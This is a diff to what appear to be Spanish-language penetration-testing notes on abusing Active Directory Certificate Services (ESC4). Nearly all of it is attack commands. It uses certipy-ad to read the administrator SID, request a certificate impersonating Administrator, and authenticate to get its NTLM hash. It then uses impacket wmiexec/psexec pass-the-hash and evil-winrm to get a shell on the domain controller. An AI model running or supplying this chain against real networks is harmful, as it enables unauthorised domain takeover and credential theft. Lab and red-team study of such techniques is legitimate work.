@@ -48,6 +48,19 @@ Donde se obtiene:
 	- CA Name 
 	- Template Name  
 	- Enrollment Rights -> (Quién puede solicitar el certificado directamente)
+
+# En el comando Find se obtiene algo similar 
+NOTA:
+	[*] Checking web enrollment for CA 'Orion-CA' @ 'COMET.orion.local'
+
+Donde:
+	Certificate Authorities
+	    CA Name     : Orion-CA            → -ca
+	    DNS Name    : COMET.orion.local   → -target
+
+Paso 0:
+# Obtener el SID
+❯ certipy-ad account -u user@domain.local -p 'P@$$w0rd123!' -dc-ip IP_DC -user administrator read
 ```
 
 ## ESC 4: Forma 1 - AD Moderno
@@ -69,19 +82,14 @@ Paso 2:
 ```
 
 ```bash 
-Paso 3: Si el AD es moderno esta es la mejor opción 
-# Obtener el SID del AD 
-❯ nxc ldap IP_DC -u user -p 'P@$$w0rd123!' --get-sid
-	Domain SID S-1-5-21-3085872742-570972823-736764132
-
+Paso 3:
 # Solicitar un certificado como Administrador 
-❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -target FQDN -template 'Template_Name' -upn 'Administrator@domain.local' -sid S-1-5-21-3085872742-570972823-736764132-500
-	# Colocar el -500 al final del sid ya que se refiere al usuario admin
+❯ certipy-ad req -u 'user@domain.local' -p 'P@$$w0rd123!' -dc-ip IP_DC -ca 'CA_Name' -target DNS_Name -template 'Template_Name' -upn administrator@domain.local -sid S-1-5-21-3085872742-570972823-736764132-500
 
 Paso 4:
 Opción 1
-# Autenticarse con el certificado obtenido
-❯ certipy-ad auth -pfx administrator.pfx -dc-ip IP_DC
+# Autenticarse con el certificado obtenido y obtener el hash NTLM 
+❯ certipy-ad auth -pfx administrator.pfx -domain domain.local -dc-ip IP_DC
 
 Opción 2
 # Autenticarse con el certificado obtenido y obtener una shell ldap
@@ -102,6 +110,7 @@ Opción 2
 
 Paso 6:
 # Ingresar al server 
+❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
 ❯ impacket-psexec administrator@<IP> -hashes :NThash
 ❯ evil-winrm -i IP_DC -u user -p 'P@$$w0rd123!'
 
